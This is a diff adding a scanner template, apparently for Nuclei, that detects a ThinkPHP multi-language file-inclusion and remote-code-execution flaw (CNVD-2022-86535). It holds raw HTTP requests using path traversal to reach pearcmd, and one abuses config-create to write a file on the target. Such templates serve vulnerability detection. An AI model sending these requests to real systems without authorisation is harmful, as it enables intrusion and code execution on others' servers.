@@ -1,0 +1,43 @@
+id: CNVD-2022-86535
+info:
+  name: ThinkPHP Multi Languag - File Inc & Remote Code Execution (RCE)
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2022
+  - thinkphp
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'GET /?lang=../../../../../usr/local/php/pearcmd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - 'GET / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    think-lang: ../../../../../usr/local/php/pearcmd
+
+    '
+  - 'GET /?+config-create+/&lang=../../../../../../../../../../../usr/local/lib/php/pearcmd&/safedog()+{{rand_base(10)}}.log
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - think_lang=..%2F..%2F..%2F..%2F
+  - type: word
+    part: all
+    condition: and
+    words:
+    - CONFIGURATION
+    - Successfully created
